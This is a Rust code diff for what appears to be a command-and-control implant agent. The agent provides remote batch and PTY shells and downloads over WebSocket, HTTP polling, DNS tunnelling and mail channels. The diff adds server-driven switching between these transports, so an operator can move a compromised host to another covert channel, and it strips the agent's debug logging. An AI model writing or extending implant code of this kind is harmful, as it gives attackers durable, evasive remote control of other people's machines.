@@ -1,4 +1,4 @@
-use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::atomic::{AtomicBool, AtomicU64, AtomicUsize, Ordering};
 use std::sync::{Arc, Mutex};
 use std::time::Duration;
 
@@ -67,40 +67,46 @@ pub(crate) enum Event {
     Resize { cols: u16, rows: u16 },
     PtyClose,
     Control(Value),
+    Reconfigure(Value),
 }
 
 pub(crate) struct Runtime {
-    ws_url: String,
-    http_url: String,
     token: String,
     agent_id: String,
-    hello: Value,
+    hello: Mutex<Value>,
     events: mpsc::UnboundedSender<Event>,
     out: Arc<Mutex<Option<mpsc::UnboundedSender<Value>>>>,
     connected: Arc<AtomicBool>,
     ws_pending: Arc<AtomicBool>,
     poll_cancel: Arc<AtomicBool>,
+    /// Bumped on every transport swap so stale retries go quiet.
+    epoch: Arc<AtomicU64>,
     batch: tokio::sync::Mutex<BatchShell>,
     pty: tokio::sync::Mutex<Option<PtyShell>>,
     outbox: Outbox,
     /// Largest download chunk this transport can carry in one frame.
-    download_cap: usize,
+    download_cap: Arc<AtomicUsize>,
 }
 
-fn spawn_ws(rt: Arc<Runtime>) {
+pub(crate) fn hello_value(rt: &Runtime) -> Value {
+    rt.hello.lock().expect("hello mutex").clone()
+}
+
+fn set_hello(rt: &Runtime, value: Value) {
+    *rt.hello.lock().expect("hello mutex") = value;
+}
+
+fn spawn_ws(rt: Arc<Runtime>, ws_url: String, epoch: u64) -> JoinHandle<()> {
     if rt.ws_pending.swap(true, Ordering::SeqCst) {
-        return;
+        return tokio::spawn(async {});
     }
     tokio::spawn(async move {
-        let connected = tokio_tungstenite::connect_async(rt.ws_url.as_str()).await;
+        let connected = tokio_tungstenite::connect_async(ws_url.as_str()).await;
         let Ok((socket, _)) = connected else {
-            if std::env::var("C2_AGENT_DEBUG").is_ok() {
-                if let Err(error) = &connected {
-                    eprintln!("[agent] ws connect {} failed: {error}", rt.ws_url);
-                }
-            }
             rt.ws_pending.store(false, Ordering::SeqCst);
-            let _ = rt.events.send(Event::Down);
+            if rt.epoch.load(Ordering::SeqCst) == epoch {
+                let _ = rt.events.send(Event::Down);
+            }
             return;
         };
         let (mut sink, mut stream) = socket.split();
@@ -122,14 +128,18 @@ fn spawn_ws(rt: Arc<Runtime>) {
         });
 
         if write_tx
-            .send(Message::Text(rt.hello.to_string().into()))
+            .send(Message::Text(hello_value(&rt).to_string().into()))
             .is_err()
         {
             rt.connected.store(false, Ordering::SeqCst);
-            let _ = rt.events.send(Event::Down);
+            if rt.epoch.load(Ordering::SeqCst) == epoch {
+                let _ = rt.events.send(Event::Down);
+            }
             return;
         }
-        let _ = rt.events.send(Event::Up);
+        if rt.epoch.load(Ordering::SeqCst) == epoch {
+            let _ = rt.events.send(Event::Up);
+        }
 
         loop {
             tokio::select! {
@@ -169,8 +179,10 @@ fn spawn_ws(rt: Arc<Runtime>) {
         let _ = tokio::time::timeout(Duration::from_secs(2), writer).await;
         rt.connected.store(false, Ordering::SeqCst);
         *rt.out.lock().expect("out mutex") = None;
-        let _ = rt.events.send(Event::Down);
-    });
+        if rt.epoch.load(Ordering::SeqCst) == epoch {
+            let _ = rt.events.send(Event::Down);
+        }
+    })
 }
 
 pub(crate) fn route_incoming(rt: &Runtime, value: &Value) {
@@ -212,11 +224,14 @@ pub(crate) fn route_incoming(rt: &Runtime, value: &Value) {
         Some(msg::DOWNLOAD) => {
             let _ = rt.events.send(Event::Control(value.clone()));
         }
+        Some(msg::RECONFIGURE) => {
+            let _ = rt.events.send(Event::Reconfigure(value.clone()));
+        }
         _ => {}
     }
 }
 
-fn start_poll(rt: Arc<Runtime>) -> JoinHandle<()> {
+fn start_poll(rt: Arc<Runtime>, http_url: String) -> JoinHandle<()> {
     tokio::spawn(async move {
         let client = reqwest::Client::new();
         let (tx, mut rx) = mpsc::unbounded_channel::<Value>();
@@ -226,7 +241,7 @@ fn start_poll(rt: Arc<Runtime>) -> JoinHandle<()> {
 
         let poster = {
             let client = client.clone();
-            let base = rt.http_url.clone();
+            let base = http_url.clone();
             let token = rt.token.clone();
             let agent_id = rt.agent_id.clone();
             let cancel = rt.poll_cancel.clone();
@@ -248,9 +263,9 @@ fn start_poll(rt: Arc<Runtime>) -> JoinHandle<()> {
 
         let heartbeat = {
             let client = client.clone();
-            let base = rt.http_url.clone();
+            let base = http_url.clone();
             let token = rt.token.clone();
-            let hello = rt.hello.clone();
+            let hello = hello_value(&rt);
             let agent_id = rt.agent_id.clone();
             let cancel = rt.poll_cancel.clone();
             tokio::spawn(async move {
@@ -279,7 +294,7 @@ fn start_poll(rt: Arc<Runtime>) -> JoinHandle<()> {
 
         while !rt.poll_cancel.load(Ordering::SeqCst) {
             let response = client
-                .get(format!("{}/poll?agent={}", rt.http_url, rt.agent_id))
+                .get(format!("{}/poll?agent={}", http_url, rt.agent_id))
                 .bearer_auth(&rt.token)
                 .send()
                 .await;
@@ -648,7 +663,7 @@ pub async fn run(args: AgentArgs) {
         hello["mailbox"] = json!(mailbox);
     }
 
-    let resolved = match args.gateway.clone() {
+    let mut resolved = match args.gateway.clone() {
         Some(gateway) => {
             let config = provision_loop(&gateway, &hello).await;
             match resolved_from_config(&config, &mut hello) {
@@ -686,69 +701,32 @@ pub async fn run(args: AgentArgs) {
     };
     let outbox = Outbox::spawn(send, Duration::from_secs(2));
 
-    if std::env::var("C2_AGENT_DEBUG").is_ok() {
-        eprintln!(
-            "[agent {}] transport={} ws={} http={} dns={:?} mail={}",
-            std::time::SystemTime::now()
-                .duration_since(std::time::UNIX_EPOCH)
-                .map(|value| value.as_millis())
-                .unwrap_or(0),
-            resolved.transport,
-            resolved.ws_url,
-            resolved.http_url,
-            resolved.dns_server,
-            resolved.mail.is_some()
-        );
-    }
     let transport_dns = resolved.transport.eq_ignore_ascii_case("dns");
     let transport_mail = resolved.transport.to_ascii_lowercase().starts_with("mail");
+    let _ = (transport_dns, transport_mail);
     let rt = Arc::new(Runtime {
-        ws_url: resolved.ws_url.clone(),
-        http_url: resolved.http_url.clone(),
         token: hello
             .get("token")
             .and_then(Value::as_str)
             .unwrap_or_default()
             .to_string(),
         agent_id,
-        hello,
+        hello: Mutex::new(hello),
         events,
         out,
         connected: Arc::new(AtomicBool::new(false)),
         ws_pending: Arc::new(AtomicBool::new(false)),
         poll_cancel: Arc::new(AtomicBool::new(false)),
+        epoch: Arc::new(AtomicU64::new(0)),
         batch: tokio::sync::Mutex::new(BatchShell::new()),
         pty: tokio::sync::Mutex::new(None),
         outbox,
-        download_cap: if transport_dns {
-            // Query names carry 35 bytes per packet and the server reassembles
-            // at most MAX_FRAME_CHUNKS of them.
-            1000
-        } else if transport_mail {
-            16 * 1024
-        } else {
-            usize::MAX
-        },
+        download_cap: Arc::new(AtomicUsize::new(download_cap(&resolved.transport))),
     });
 
-    if transport_dns {
-        let server = resolved.dns_server.clone().expect("resolved");
-        // The DNS loop only moves frames; task execution stays on the event
-        // loop below, exactly like the WS and poll transports.
-        tokio::spawn(dns_client::run(rt.clone(), server));
-    } else if transport_mail {
-        let (config, address, server_address) = resolved.mail.clone().expect("resolved");
-        tokio::spawn(mail_client::run(
-            rt.clone(),
-            config,
-            address,
-            server_address,
-        ));
-    } else if resolved.force_poll || std::env::var("C2_FORCE_POLL").ok().as_deref() == Some("1") {
-        let _poll = start_poll(rt.clone());
-    } else {
-        spawn_ws(rt.clone());
-    }
+    let mut epoch = 0u64;
+    let mut handles: Vec<JoinHandle<()>> = Vec::new();
+    start_transport(&rt, &resolved, epoch, &mut handles);
 
     let mut failures: u32 = 0;
     let mut poll_handle: Option<JoinHandle<()>> = None;
@@ -783,9 +761,12 @@ pub async fn run(args: AgentArgs) {
                         }
                     }
                     Event::Down => {
+                        if rt.epoch.load(Ordering::SeqCst) != epoch {
+                            continue;
+                        }
                         failures += 1;
                         if failures >= 3 && poll_handle.is_none() {
-                            poll_handle = Some(start_poll(rt.clone()));
+                            poll_handle = Some(start_poll(rt.clone(), resolved.http_url.clone()));
                         }
                         let delay = if poll_handle.is_some() {
                             Duration::from_secs(30)
@@ -793,10 +774,14 @@ pub async fn run(args: AgentArgs) {
                             Duration::from_secs(5)
                         };
                         let retry = rt.clone();
+                        let retry_url = resolved.ws_url.clone();
+                        let retry_epoch = epoch;
                         tokio::spawn(async move {
                             tokio::time::sleep(delay).await;
-                            if !retry.connected.load(Ordering::SeqCst) {
-                                spawn_ws(retry);
+                            if retry.epoch.load(Ordering::SeqCst) == retry_epoch
+                                && !retry.connected.load(Ordering::SeqCst)
+                            {
+                                spawn_ws(retry.clone(), retry_url, retry_epoch);
                             }
                         });
                     }
@@ -809,8 +794,78 @@ pub async fn run(args: AgentArgs) {
                     Event::Control(value) => {
                         tokio::spawn(download::handle(rt.clone(), value));
                     }
+                    Event::Reconfigure(value) => {
+                        let config = value.get("config").cloned().unwrap_or(value.clone());
+                        let mut updated_hello = hello_value(&rt);
+                        match resolved_from_config(&config, &mut updated_hello) {
+                            Ok(next) => {
+                                for handle in handles.drain(..) {
+                                    handle.abort();
+                                }
+                                if let Some(handle) = poll_handle.take() {
+                                    handle.abort();
+                                }
+                                *rt.out.lock().expect("out mutex") = None;
+                                rt.connected.store(false, Ordering::SeqCst);
+                                rt.ws_pending.store(false, Ordering::SeqCst);
+                                rt.poll_cancel.store(true, Ordering::SeqCst);
+                                failures = 0;
+                                epoch = rt.epoch.fetch_add(1, Ordering::SeqCst) + 1;
+                                set_hello(&rt, updated_hello);
+                                rt.download_cap
+                                    .store(download_cap(&next.transport), Ordering::SeqCst);
+                                eprintln!(
+                                    "-- transport switched to {} by server --",
+                                    next.transport
+                                );
+                                resolved = next;
+                                start_transport(&rt, &resolved, epoch, &mut handles);
+                            }
+                            Err(error) => {
+                                eprintln!("reconfigure: {error}");
+                            }
+                        }
+                    }
                 }
             }
         }
+    }
+}
+
+fn download_cap(transport: &str) -> usize {
+    if transport.eq_ignore_ascii_case("dns") {
+        // Query names carry 35 bytes per packet and the server reassembles at
+        // most MAX_FRAME_CHUNKS of them.
+        1000
+    } else if transport.to_ascii_lowercase().starts_with("mail") {
+        16 * 1024
+    } else {
+        usize::MAX
+    }
+}
+
+fn start_transport(
+    rt: &Arc<Runtime>,
+    resolved: &Resolved,
+    epoch: u64,
+    handles: &mut Vec<JoinHandle<()>>,
+) {
+    if resolved.transport.eq_ignore_ascii_case("dns") {
+        let server = resolved.dns_server.clone().expect("resolved");
+        // The DNS loop only moves frames; task execution stays on the event
+        // loop, exactly like the WS and poll transports.
+        handles.push(tokio::spawn(dns_client::run(rt.clone(), server)));
+    } else if resolved.transport.to_ascii_lowercase().starts_with("mail") {
+        let (config, address, server_address) = resolved.mail.clone().expect("resolved");
+        handles.push(tokio::spawn(mail_client::run(
+            rt.clone(),
+            config,
+            address,
+            server_address,
+        )));
+    } else if resolved.force_poll || std::env::var("C2_FORCE_POLL").ok().as_deref() == Some("1") {
+        handles.push(start_poll(rt.clone(), resolved.http_url.clone()));
+    } else {
+        handles.push(spawn_ws(rt.clone(), resolved.ws_url.clone(), epoch));
     }
 }
